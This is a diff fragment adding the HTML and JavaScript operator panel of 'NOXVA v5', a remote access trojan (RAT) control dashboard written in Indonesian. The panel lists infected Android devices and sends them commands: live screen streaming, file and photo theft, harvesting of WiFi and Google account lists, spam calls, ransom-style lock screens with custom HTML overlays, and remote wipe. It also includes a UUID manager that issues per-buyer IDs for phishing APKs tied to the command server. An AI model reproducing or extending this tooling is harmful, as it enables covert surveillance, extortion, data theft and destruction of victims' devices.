+        <button class="cmd-btn danger" onclick="lockChat()" style="width:100%;">LOCK CHAT</button>
+      </div>
+
+      <div class="danger-box" style="border-color:var(--green);background:rgba(0,168,89,0.08);">
+        <h4 style="color:var(--green);">UNLOCK</h4>
+        <p>Lepas semua jenis lock di device target.</p>
+        <button class="cmd-btn good" onclick="unlockTarget()" style="width:100%;">UNLOCK TARGET</button>
+      </div>
+
+      <div class="danger-box">
+        <h4>CUSTOM LOCK HTML</h4>
+        <p>Upload HTML overlay kustom.</p>
+        <input type="file" id="customLockFile" accept=".html,.htm" style="color:var(--ink);margin-bottom:8px;font-size:11px;">
+        <button class="cmd-btn danger" onclick="uploadCustomLock()" style="width:100%;">UPLOAD & APPLY</button>
+      </div>
+
+      <div class="danger-box">
+        <h4>WIPE / FACTORY RESET</h4>
+        <p>Hapus seluruh data target dan reset ke setelan pabrik. Tidak bisa dibatalkan.</p>
+        <button class="cmd-btn danger" onclick="openWipeModal()" style="width:100%;">WIPE DATA</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="scrim" id="scrim"></div>
+<aside class="drawer" id="drawer">
+  <div class="drawer-head"><h2>NOXVA</h2><button class="drawer-close" id="drawerClose"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3"><line x1="5" y1="5" x2="19" y2="19"/><line x1="19" y1="5" x2="5" y2="19"/></svg></button></div>
+  <nav class="drawer-nav">
+    <a class="nav-item-link" href="dashboard.html">Dashboard</a>
+    <a class="nav-item-link active" href="rat_control.html">RAT Control</a>
+    <a class="nav-item-link" id="uuidManagerLink">UUID Manager</a>
+    <a class="nav-item-link" href="build_apk.html">Build APK</a>
+    <a class="nav-item-link" href="informasi.html" style="background:#0a2030;border-color:#007bff;color:#007bff;">Rules & Info</a>
+  </nav>
+  <div class="drawer-foot">NOXVA v5 · NAELGHUB</div>
+</aside>
+
+<div class="toast" id="toast"></div>
+
+<div class="modal" id="wipeModal">
+  <div class="modal-box">
+    <h3>Konfirmasi Wipe</h3>
+    <p>Perangkat target akan di-reset ke setelan pabrik. Semua data hilang permanen. Lanjutkan?</p>
+    <div class="modal-actions">
+      <button class="cmd-btn" onclick="closeWipeModal()">BATAL</button>
+      <button class="cmd-btn danger" onclick="confirmWipe()">WIPE</button>
+    </div>
+  </div>
+</div>
+
+<div class="modal" id="uuidModal">
+  <div class="modal-box" style="max-width:520px;">
+    <h3>UUID Manager (config.json)</h3>
+    <div class="uuid-tip">
+      Setiap APK butuh <b>1 UUID unik</b> di dalam <code>config.json</code> (field <code>"sha"</code>). 
+      Jika kamu build APK Phising, ambil UUID di sini agar terhubung ke C2.
+    </div>
+    <div class="uuid-form">
+      <input type="text" class="uuid-input" id="uuidLabelInput" placeholder="Label buyer..." maxlength="40">
+      <button class="uuid-gen-btn" id="uuidGenBtn">GENERATE</button>
+    </div>
+    <div class="uuid-list" id="uuidList">
+      <div class="empty-state" style="padding:20px;">Belum ada UUID.</div>
+    </div>
+    <div class="modal-actions" style="margin-top:14px;">
+      <button class="cmd-btn" onclick="closeUuidModal()" style="width:100%;">TUTUP</button>
+    </div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" onclick="closeLightbox(event)">
+  <button class="lightbox-close" onclick="closeLightbox()">X</button>
+  <img id="lightboxImg" alt="">
+</div>
+
+<nav class="bottom-nav">
+  <a href="dashboard.html" class="nav-item">
+    <div class="nav-icon-wrap"><svg class="nav-icon" viewBox="0 0 24 24"><path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"/></svg></div><span>Home</span>
+  </a>
+  <a href="tools1.html" class="nav-item">
+    <div class="nav-icon-wrap"><svg class="nav-icon" viewBox="0 0 24 24"><polyline points="16 18 22 12 16 6"/><polyline points="8 6 2 12 8 18"/></svg></div><span>Tools</span>
+  </a>
+  <div class="nav-center-wrap">
+    <a href="rat_control.html" class="nav-center-btn active">
+      <svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+    </a>
+  </div>
+  <a href="bug.html" class="nav-item">
+    <div class="nav-icon-wrap"><svg class="nav-icon" viewBox="0 0 24 24"><path d="M14.7 6.3a1 1 0 0 0 0 1.4l1.6 1.6a1 1 0 0 0 1.4 0l3.77-3.77a6 6 0 0 1-7.94 7.94l-6.91 6.91a2.12 2.12 0 0 1-3-3l6.91-6.91a6 6 0 0 1 7.94-7.94l-3.76 3.76z"/></svg></div><span>Bug</span>
+  </a>
+  <a href="build_apk.html" class="nav-item">
+    <div class="nav-icon-wrap"><svg class="nav-icon" viewBox="0 0 24 24"><path d="M21 16V8a2 2 0 0 0-1-1.73l-7-4a2 2 0 0 0-2 0l-7 4A2 2 0 0 0 3 8v8a2 2 0 0 0 1 1.73l7 4a2 2 0 0 0 2 0l7-4A2 2 0 0 0 21 16z"/><polyline points="3.27 6.96 12 12.01 20.73 6.96"/><line x1="12" y1="22.08" x2="12" y2="12"/></svg></div><span>Build</span>
+  </a>
+</nav>
+
+<script>
+(function(){
+  const token = localStorage.getItem('token');
+  if (!token) { window.location.href = 'login.html'; return; }
+
+  const $ = id => document.getElementById(id);
+  const state = {
+    ws: null, wsOpen: false, reconnectTimer: null,
+    devices: new Map(), selected: new Set(),
+    activeDetailId: null, searchTerm: '',
+    responses: {}, galleryCache: [],
+    screenActive: false,
+    chatLocal: {}
+  };
+  let chatPollTimer = null;
+
+  let toastTimer;
+  function toast(msg){
+    const el = $('toast'); if (!el) return;
+    el.textContent = msg; el.classList.add('show');
+    clearTimeout(toastTimer); toastTimer = setTimeout(() => el.classList.remove('show'), 2600);
+  }
+  function cLine(text, cls){
+    const box = $('consoleBox'); if (!box) return;
+    const line = document.createElement('div');
+    line.className = 'cline ' + (cls || '');
+    line.textContent = '[' + new Date().toLocaleTimeString('en-GB', {hour12:false}) + '] ' + text;
+    box.appendChild(line); box.scrollTop = box.scrollHeight;
+    while (box.children.length > 200) box.removeChild(box.firstChild);
+  }
+  function esc(s){ return String(s == null ? '' : s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c])); }
+  function fmtBytes(b){
+    if (!b) return '0 B';
+    const u = ['B','KB','MB','GB']; let i = 0; let n = b;
+    while (n >= 1024 && i < u.length-1){ n /= 1024; i++; }
+    return n.toFixed(1) + ' ' + u[i];
+  }
+
+  // Drawer
+  $('menuBtn').onclick = () => { $('drawer').classList.add('open'); $('scrim').classList.add('open'); };
+  $('drawerClose').onclick = () => { $('drawer').classList.remove('open'); $('scrim').classList.remove('open'); };
+  $('scrim').onclick = () => { $('drawer').classList.remove('open'); $('scrim').classList.remove('open'); };
+
+  // UUID Manager
+  const UUID_KEY = '__noxva_uuids_v1';
+  function loadUuids(){ try { return JSON.parse(localStorage.getItem(UUID_KEY) || '[]'); } catch(_){ return []; } }
+  function saveUuids(list){ try { localStorage.setItem(UUID_KEY, JSON.stringify(list)); } catch(_){} }
+  function genUUID(){
+    try { if (window.crypto && crypto.randomUUID) return crypto.randomUUID(); } catch(_){}
+    return 'xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx'.replace(/[xy]/g, c => {
+      const r = (Math.random() * 16) | 0;
+      const v = c === 'x' ? r : (r & 0x3) | 0x8;
+      return v.toString(16);
+    });
+  }
+  function renderUuids(){
+    const list = loadUuids();
+    const box = $('uuidList'); if (!box) return;
+    if (!list.length){ box.innerHTML = '<div class="empty-state" style="padding:20px;">Belum ada UUID. Ketik label lalu GENERATE.</div>'; return; }
+    box.innerHTML = list.map((u, i) => {
+      const t = new Date(u.time).toLocaleString('id-ID', {day:'2-digit',month:'short',year:'numeric',hour:'2-digit',minute:'2-digit',hour12:false});
+      return '<div class="uuid-card"><div class="uuid-info">'
+        + '<div class="uuid-label">' + esc(u.label || 'unnamed') + '</div>'
+        + '<div class="uuid-value">' + esc(u.uuid) + '</div>'
+        + '<div class="uuid-time">' + esc(t) + '</div>'
+        + '</div><div class="uuid-actions">'
+        + '<button class="uuid-btn" data-copy-uuid="' + i + '">COPY</button>'
+        + '<button class="uuid-btn danger" data-del-uuid="' + i + '">X</button>'
+        + '</div></div>';
+    }).join('');
+    box.querySelectorAll('[data-copy-uuid]').forEach(b => b.addEventListener('click', () => {
+      const u = loadUuids()[parseInt(b.getAttribute('data-copy-uuid'))]; if (!u) return;
+      try {
+        if (navigator.clipboard && navigator.clipboard.writeText) navigator.clipboard.writeText(u.uuid).then(() => toast('UUID copied'));
+        else { const ta = document.createElement('textarea'); ta.value = u.uuid; document.body.appendChild(ta); ta.select(); document.execCommand('copy'); ta.remove(); toast('UUID copied'); }
+      } catch(_){ toast('Copy failed'); }
+    }));
+    box.querySelectorAll('[data-del-uuid]').forEach(b => b.addEventListener('click', () => {
+      const idx = parseInt(b.getAttribute('data-del-uuid'));
+      const list2 = loadUuids();
+      if (!list2[idx]) return;
+      if (!confirm('Hapus UUID "' + (list2[idx].label || 'unnamed') + '"?')) return;
+      list2.splice(idx, 1); saveUuids(list2); renderUuids(); toast('Deleted');
+    }));
+  }
+  window.closeUuidModal = () => $('uuidModal').classList.remove('show');
+  const uuidLink = $('uuidManagerLink');
+  if (uuidLink) uuidLink.addEventListener('click', (e) => {
+    e.preventDefault();
+    $('drawer').classList.remove('open'); $('scrim').classList.remove('open');
+    renderUuids(); $('uuidModal').classList.add('show');
+  });
+  const uuidGenBtn = $('uuidGenBtn');
+  if (uuidGenBtn) uuidGenBtn.addEventListener('click', () => {
+    const label = (($('uuidLabelInput').value || '').trim()) || ('buyer_' + Date.now().toString(36));
+    const list = loadUuids();
+    const newUuid = genUUID();
+    list.unshift({ uuid: newUuid, label, time: Date.now() });
+    saveUuids(list);
+    $('uuidLabelInput').value = '';
+    renderUuids();
+    try {
+      if (navigator.clipboard && navigator.clipboard.writeText) navigator.clipboard.writeText(newUuid).then(() => toast('UUID copied'));
+      else toast('UUID: ' + newUuid);
+    } catch(_){ toast('UUID: ' + newUuid); }
+  });
+
+  // WS
+  function wsUrl(){ return (location.protocol === 'https:' ? 'wss:' : 'ws:') + '//' + location.host + '/rat'; }
+  function connectWs(){
+    try { state.ws = new WebSocket(wsUrl()); } catch(e){ scheduleReconnect(); return; }
+    state.ws.onopen = () => {
+      state.wsOpen = true;
+      $('wsDot').className = 'ws-dot online';
+      $('wsLabel').textContent = 'LIVE';
+      state.ws.send(JSON.stringify({ type: 'admin', token }));
+      cLine('WS connected', 'ok');
+    };
+    state.ws.onmessage = (e) => {
+      let msg; try { msg = JSON.parse(e.data); } catch(_){ return; }
+      if (msg.type === 'admin_ok'){
+        state.devices.clear();
+        (msg.devices || []).forEach(d => state.devices.set(d.id, d));
+        renderDevices(); cLine('Synced ' + state.devices.size + ' device(s)', 'ok');
+      } else if (msg.type === 'admin_error'){
+        toast('Admin auth: ' + msg.message); cLine('Auth failed: ' + msg.message, 'err');
+      } else if (msg.type === 'device_connect'){
+        state.devices.set(msg.device.id, msg.device);
+        renderDevices(); cLine('CONNECT ' + msg.device.id, 'ok');
+      } else if (msg.type === 'device_disconnect'){
+        state.devices.delete(msg.deviceId);
+        state.selected.delete(msg.deviceId);
+        if (state.activeDetailId === msg.deviceId){ state.activeDetailId = null; closeDetail(); }
+        renderDevices(); cLine('DISCONNECT ' + msg.deviceId, 'dim');
+      } else if (msg.type === 'device_response'){
+        handleResponse(msg.deviceId, msg.data);
+      } else if (msg.type === 'screen_frame'){
+        if (state.activeDetailId === msg.deviceId && msg.frame){
+          const img = $('screenImg'); if (!img) return;
+          img.src = 'data:image/jpeg;base64,' + msg.frame;
+          img.style.display = 'block';
+          const em = $('screenEmpty'); if (em) em.style.display = 'none';
+          state.screenActive = true;
+        }
+      }
+    };
+    state.ws.onclose = () => {
+      state.wsOpen = false;
+      $('wsDot').className = 'ws-dot offline';
+      $('wsLabel').textContent = 'RETRY';
+      scheduleReconnect();
+    };
+    state.ws.onerror = () => { try { state.ws.close(); } catch(_){} };
+  }
+  function scheduleReconnect(){ clearTimeout(state.reconnectTimer); state.reconnectTimer = setTimeout(connectWs, 2000); }
+
+  function handleResponse(deviceId, data){
+    if (!data) return;
+    if (!state.responses[deviceId]) state.responses[deviceId] = {};
+    if (data.action) state.responses[deviceId][data.action] = data;
+    cLine(deviceId + ' :: ' + (data.action || '?') + (data.error ? ' ERR ' + data.error : ''), data.error ? 'err' : 'ok');
+    if (state.activeDetailId !== deviceId) return;
+    if (data.action === 'wifi_list') renderWifi(data.data || []);
+    if (data.action === 'gmail_list') renderGmail(data.data || []);
+    if (data.action === 'file_list') loadFiles();
+    if (data.action === 'gallery_list') loadGallery();
+    if (data.action === 'chat_msg') loadChat();
+  }
+
+  function filteredDevices(){
+    const list = Array.from(state.devices.values());
+    const q = state.searchTerm.trim().toLowerCase();
+    if (!q) return list;
+    return list.filter(d => ((d.id||'')+' '+(d.model||'')+' '+(d.androidVer||'')+' '+(d.source||'')).toLowerCase().includes(q));
+  }
+  function renderDevices(){
+    const all = filteredDevices();
+    $('statTotal').textContent = state.devices.size;
+    $('statOnline').textContent = all.length;
+    $('statSelected').textContent = state.selected.size;
+    $('batchBar').classList.toggle('show', state.selected.size > 0);
+    $('batchCount').textContent = state.selected.size;
+    $('heroInfo').textContent = all.length + ' device online · real-time';
+    const box = $('deviceList');
+    if (all.length === 0){
+      box.innerHTML = '<div class="empty-state">' + (state.searchTerm ? 'Tidak ada device cocok dengan "' + esc(state.searchTerm) + '"' : 'Menunggu device online...<br><small style="opacity:0.6;font-size:10px;">Install APK atau buka web RAT</small>') + '</div>';
+      return;
+    }
+    box.innerHTML = all.map(d => {
+      const sel = state.selected.has(d.id);
+      const act = state.activeDetailId === d.id;
+      const initial = (d.model || 'D').charAt(0).toUpperCase();
+      return '<div class="device-card ' + (sel?'selected ':'') + (act?'active-detail':'') + '" data-id="' + esc(d.id) + '">'
+        + '<div class="device-check ' + (sel?'on':'') + '" data-check="' + esc(d.id) + '">' + (sel?'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><polyline points="20 6 9 17 4 12"/></svg>':'') + '</div>'
+        + '<div class="device-avatar">' + esc(initial) + '</div>'
+        + '<div class="device-info"><div class="device-model">' + esc(d.model || 'Unknown Device') + '</div><div class="device-id">' + esc(d.id) + '</div></div>'
+        + '<div class="device-status"></div></div>';
+    }).join('');
+    box.querySelectorAll('.device-card').forEach(card => {
+      const id = card.dataset.id;
+      const check = card.querySelector('.device-check');
+      if (check) check.addEventListener('click', (e) => { e.stopPropagation(); toggleSelect(id); });
+      card.addEventListener('click', () => selectDevice(id));
+    });
+  }
+  function toggleSelect(id){ if (state.selected.has(id)) state.selected.delete(id); else state.selected.add(id); renderDevices(); }
+  function clearSelection(){ state.selected.clear(); renderDevices(); }
+  function selectDevice(id){ state.activeDetailId = id; renderDevices(); renderDetail(); }
+  function closeDetail(){
+    $('detailPanel').classList.remove('show');
+    $('screenImg').style.display = 'none';
+    $('screenEmpty').style.display = 'block';
+    clearInterval(chatPollTimer); chatPollTimer = null;
+  }
+  function renderDetail(){
+    const d = state.devices.get(state.activeDetailId);
+    if (!d){ closeDetail(); return; }
+    $('detailPanel').classList.add('show');
+    $('detailModel').textContent = d.model || 'Unknown Device';
+    $('detailId').textContent = 'ID: ' + d.id;
+    $('infoModel').textContent = d.model || '-';
+    $('infoOs').textContent = d.androidVer || d.os || '-';
+    $('infoSource').textContent = d.source || 'apk';
+    $('infoStatus').textContent = 'ONLINE';
+    $('infoStatus').style.color = 'var(--green)';
+    loadFiles(); loadGallery();
+  }
+
+  document.querySelectorAll('.tab-btn').forEach(btn => {
+    btn.addEventListener('click', () => {
+      document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+      document.querySelectorAll('.panel').forEach(p => p.classList.remove('active'));
+      btn.classList.add('active');
+      const p = $(btn.dataset.tab); if (p) p.classList.add('active');
+      clearInterval(chatPollTimer); chatPollTimer = null;
+      if (btn.dataset.tab === 'p-files') loadFiles();
+      if (btn.dataset.tab === 'p-gallery') loadGallery();
+      if (btn.dataset.tab === 'p-chat') { loadChat(); chatPollTimer = setInterval(loadChat, 2500); }
+    });
+  });
+
+  async function sendCmd(action, extra){
+    const deviceId = state.activeDetailId;
+    if (!deviceId) return;
+    try {
+      const r = await fetch('/api/rat/command', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', 'Authorization': 'Bearer ' + token },
+        body: JSON.stringify({ deviceId, action, extra })
+      });
+      const j = await r.json().catch(() => ({}));
+      if (!r.ok){ toast(j.error || 'Command gagal'); cLine('CMD FAIL ' + action + ': ' + (j.error || r.status), 'err'); return; }
+      cLine('CMD ' + action + ' → ' + deviceId, 'info');
+    } catch(e){ toast('Err: ' + e.message); }
+  }
+  window.sendCmd = sendCmd;
+
+  async function batchBroadcast(action, extra){
+    const ids = Array.from(state.selected);
+    if (!ids.length) return;
+    try {
+      const r = await fetch('/api/rat/broadcast', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', 'Authorization': 'Bearer ' + token },
+        body: JSON.stringify({ action, extra, targetIds: ids })
+      });
+      const j = await r.json().catch(() => ({}));
+      toast('Broadcast: ' + (j.sent || 0) + '/' + (j.total || 0));
+    } catch(e){ toast('Err: ' + e.message); }
+  }
+  window.batchBroadcast = batchBroadcast;
+  window.clearSelection = clearSelection;
+
+  window.sendAlert = () => { const t = prompt('Pesan alert:'); if (t) sendCmd('alert', { text: t }); };
+  window.sendRedirect = () => { const u = prompt('URL tujuan:'); if (u) sendCmd('redirect', { url: u }); };
+
+  // Files
+  window.scanFiles = () => {
+    const p = $('filePathInput').value.trim() || '/sdcard/DCIM';
+    sendCmd('list_files', { path: p });
+  };
+  async function loadFiles(){
+    const did = state.activeDetailId; if (!did) return;
+    try {
+      const r = await fetch('/api/rat/file_list?deviceId=' + encodeURIComponent(did), { headers: { 'Authorization': 'Bearer ' + token } });
+      const list = await r.json();
+      renderFiles(Array.isArray(list) ? list : []);
+    } catch(e){ cLine('Files err: ' + e.message, 'err'); }
+  }
+  window.loadFiles = loadFiles;
+  function renderFiles(list){
+    const box = $('fileList'); if (!box) return;
+    if (!list.length){
+      box.innerHTML = '<div class="empty-state">Tidak ada file tersimpan.<br><small style="opacity:0.7;font-size:9px;">Tekan SCAN FILES untuk upload.</small></div>';
+      return;
+    }
+    box.innerHTML = list.map(f => {
+      const ext = (f.name.split('.').pop() || '?').toLowerCase().slice(0,3).toUpperCase();
+      return '<div class="file-item"><div class="file-icon">' + esc(ext) + '</div>'
+        + '<div class="file-info"><div class="file-name">' + esc(f.name) + '</div>'
+        + '<div class="file-meta">' + fmtBytes(f.size) + ' · ' + new Date(f.mtime).toLocaleString('id-ID') + '</div></div>'
+        + '<button class="file-dl" onclick="downloadFile(\'' + esc(f.name).replace(/'/g,"\\'") + '\')">GET</button></div>';
+    }).join('');
+  }
+  window.downloadFile = async (name) => {
+    const did = state.activeDetailId; if (!did) return;
+    try {
+      const r = await fetch('/api/rat/file_download?deviceId=' + encodeURIComponent(did) + '&name=' + encodeURIComponent(name), { headers: { 'Authorization': 'Bearer ' + token } });
+      if (!r.ok){ toast('Gagal download'); return; }
+      const blob = await r.blob();
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a'); a.href = url; a.download = name;
+      document.body.appendChild(a); a.click(); a.remove();
+      setTimeout(() => URL.revokeObjectURL(url), 1000);
+      toast('Downloaded: ' + name);
+    } catch(e){ toast('Err: ' + e.message); }
+  };
+
+  // Gallery
+  window.snapGallery = () => sendCmd('gallery_list', { path: '/sdcard/DCIM/Camera' });
+  async function loadGallery(){
+    const did = state.activeDetailId; if (!did) return;
+    try {
+      const r = await fetch('/api/rat/captures?deviceId=' + encodeURIComponent(did), { headers: { 'Authorization': 'Bearer ' + token } });
+      const list = await r.json();
+      const imgs = (Array.isArray(list) ? list : []).filter(c => c.type === 'apk_cam' || c.type === 'web_cam' || c.type === 'apk_screen' || c.type === 'apk_gallery').slice(-60);
+      renderGallery(imgs);
+    } catch(e){ cLine('Gallery err: ' + e.message, 'err'); }
+  }
+  window.loadGallery = loadGallery;
+  function renderGallery(imgs){
+    const box = $('galleryGrid'); if (!box) return;
+    state.galleryCache = imgs;
+    if (!imgs.length){ box.innerHTML = '<div class="empty-state" style="grid-column:1/-1;">Belum ada capture.</div>'; return; }
+    box.innerHTML = imgs.map((c, i) => {
+      const src = typeof c.data === 'string' ? c.data : '';
+      const t = new Date(c.time).toLocaleTimeString('en-GB', {hour12:false});
+      return '<div class="gallery-item" onclick="openLightbox(' + i + ')"><img src="' + esc(src) + '" alt=""><div class="g-time">' + esc(t) + '</div></div>';
+    }).join('');
+  }
+  window.openLightbox = (i) => { const c = state.galleryCache[i]; if (!c) return; $('lightboxImg').src = c.data; $('lightbox').classList.add('show'); };
+  window.closeLightbox = (e) => { if (e && e.target && e.target.id === 'lightboxImg') return; $('lightbox').classList.remove('show'); };
+
+  // Screen
+  window.startScreen = () => { sendCmd('screen_start'); toast('Streaming...'); };
+  window.stopScreen = () => { sendCmd('screen_stop'); $('screenImg').style.display = 'none'; $('screenEmpty').style.display = 'block'; };
+
+  // Spam
+  window.spamCall = () => {
+    const number = $('spamCallNumber').value.trim();
+    const count = parseInt($('spamCallCount').value) || 5;
+    if (!number){ toast('Isi nomor dulu'); return; }
+    sendCmd('spam_call', { number, count });
+    cLine('Spam call ' + number + ' x' + count, 'info');
+  };
+
+  // Info
+  window.refreshWifi = () => sendCmd('wifi_list');
+  window.refreshGmail = () => sendCmd('gmail_list');
+  function renderWifi(list){
+    const box = $('wifiList'); if (!box) return;
+    if (!list.length){ box.innerHTML = '<div class="empty-state" style="padding:20px;">Tidak ada WiFi.</div>'; return; }
+    box.innerHTML = list.map(w => {
+      const ssid = typeof w === 'string' ? w : (w.SSID || w.ssid || JSON.stringify(w));
+      return '<div class="file-item"><div class="file-icon">W</div><div class="file-info"><div class="file-name">' + esc(ssid) + '</div></div></div>';
+    }).join('');
+  }
+  function renderGmail(list){
+    const box = $('gmailList'); if (!box) return;
+    if (!list.length){ box.innerHTML = '<div class="empty-state" style="padding:20px;">Tidak ada akun Google.</div>'; return; }
+    box.innerHTML = list.map(a => {
+      const email = typeof a === 'string' ? a : (a.name || a.email || JSON.stringify(a));
+      return '<div class="file-item"><div class="file-icon">G</div><div class="file-info"><div class="file-name">' + esc(email) + '</div></div></div>';
+    }).join('');
+  }
+
+  // CHAT
+  async function loadChat(){
+    const did = state.activeDetailId; if (!did) return;
+    try {
+      const r = await fetch('/api/rat/chat?id=' + encodeURIComponent(did), { headers: { 'Authorization': 'Bearer ' + token } });
+      if (!r.ok) return;
+      const msgs = await r.json();
+      renderChat(Array.isArray(msgs) ? msgs : []);
+    } catch(_){}
+  }
+  window.loadChat = loadChat;
+  function renderChat(msgs){
+    const box = $('chatMessages'); if (!box) return;
+    const did = state.activeDetailId;
+    const local = (state.chatLocal[did] || []);
+    const all = msgs.map(m => ({who: 'them', text: m.message, time: m.time || 0}))
+                    .concat(local);
+    all.sort((a,b) => (a.time||0) - (b.time||0));
+    if (!all.length){
+      box.innerHTML = '<div class="chat-empty">Belum ada chat.<br><small style="font-size:9px;">Target harus buka lock_chat.html</small></div>';
+      return;
+    }
+    box.innerHTML = all.map(m => {
+      const t = new Date(m.time || Date.now()).toLocaleTimeString('en-GB', {hour12:false});
+      return '<div class="chat-msg ' + (m.who === 'you' ? 'you' : 'them') + '">' + esc(m.text) + '<span class="time">' + t + '</span></div>';
+    }).join('');
+    box.scrollTop = box.scrollHeight;
+  }
+  window.sendChat = async () => {
+    const did = state.activeDetailId;
+    const text = ($('chatInput').value || '').trim();
+    if (!did || !text) return;
+    $('chatInput').value = '';
+    if (!state.chatLocal[did]) state.chatLocal[did] = [];
+    state.chatLocal[did].push({ who: 'you', text, time: Date.now() });
+    renderChat([]);
+    try {
+      await fetch('/api/rat/command', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', 'Authorization': 'Bearer ' + token },
+        body: JSON.stringify({ deviceId: did, action: 'chat_reply', extra: { text } })
+      });
+    } catch(_){}
+  };
+  const chatInputEl = $('chatInput');
+  if (chatInputEl) chatInputEl.addEventListener('keydown', (e) => { if (e.key === 'Enter') window.sendChat(); });
+
+  // Lock functions
+  window.lockScreenOnly = () => {
+    const did = state.activeDetailId; if (!did) return;
+    if (!confirm('Kirim lock SCREEN ke target?')) return;
+    sendCmd('lock_screen', { url: '/lock_screen.html?id=' + encodeURIComponent(did) });
+    toast('Lock Screen dikirim');
+  };
+  window.lockPassword = async () => {
+    const did = state.activeDetailId; if (!did) return;
+    const pass = ($('lockPassInput').value || '').trim();
+    if (!pass){ toast('Isi sandi dulu'); return; }
+    try {
+      const r1 = await fetch('/api/rat/set_lock', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', 'Authorization': 'Bearer ' + token },
+        body: JSON.stringify({ deviceId: did, pass })
+      });
+      if (!r1.ok){ toast('Gagal set password'); return; }
+      await sendCmd('lock_screen', { url: '/lock_password.html?id=' + encodeURIComponent(did) });
+      toast('Lock Password dikirim');
+    } catch(e){ toast('Err: ' + e.message); }
+  };
+  window.lockChat = () => {
+    const did = state.activeDetailId; if (!did) return;
+    if (!confirm('Kirim lock CHAT ke target?')) return;
+    sendCmd('lock_screen', { url: '/lock_chat.html?id=' + encodeURIComponent(did) });
+    toast('Lock Chat dikirim');
+    setTimeout(() => {
+      document.querySelector('.tab-btn[data-tab="p-chat"]').click();
+    }, 500);
+  };
+  window.unlockTarget = () => {
+    if (!state.activeDetailId) return;
+    sendCmd('unlock');
+    toast('Unlock dikirim');
+  };
+  window.uploadCustomLock = async () => {
+    const f = $('customLockFile').files[0];
+    if (!f){ toast('Pilih file HTML'); return; }
+    const html = await f.text();
+    try {
+      const r = await fetch('/api/rat/custom_lock', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', 'Authorization': 'Bearer ' + token },
+        body: JSON.stringify({ html })
+      });
+      const j = await r.json().catch(() => ({}));
+      if (!r.ok){ toast(j.error || 'Gagal'); return; }
+      toast('Custom lock tersimpan');
+      sendCmd('lock_custom');
+    } catch(e){ toast('Err: ' + e.message); }
+  };
+  window.openWipeModal = () => $('wipeModal').classList.add('show');
+  window.closeWipeModal = () => $('wipeModal').classList.remove('show');
+  window.confirmWipe = () => {
+    $('wipeModal').classList.remove('show');
+    sendCmd('wipe'); cLine('WIPE sent', 'err'); toast('Wipe terkirim');
+  };
+
+  // Fallback polling
+  setInterval(async () => {
+    try {
+      const r = await fetch('/api/rat/devices', { headers: { 'Authorization': 'Bearer ' + token } });
+      if (!r.ok) return;
+      const list = await r.json();
+      const before = state.devices.size;
+      state.devices.clear();
+      (list || []).forEach(d => state.devices.set(d.id, d));
+      if (state.devices.size !== before) renderDevices();
+    } catch(_){}
+  }, 15000);
+
+  $('searchInput').addEventListener('input', (e) => { state.searchTerm = e.target.value; renderDevices(); });
+  $('refreshBtn').addEventListener('click', async () => {
+    try {
+      const r = await fetch('/api/rat/devices', { headers: { 'Authorization': 'Bearer ' + token } });
+      const list = await r.json();
+      state.devices.clear();
+      (list || []).forEach(d => state.devices.set(d.id, d));
+      renderDevices();
+      toast('Synced ' + state.devices.size + ' device');
+    } catch(e){ toast('Sync gagal'); }
+  });
+
+  connectWs();
+})();
+</script>
+</body>
+</html>
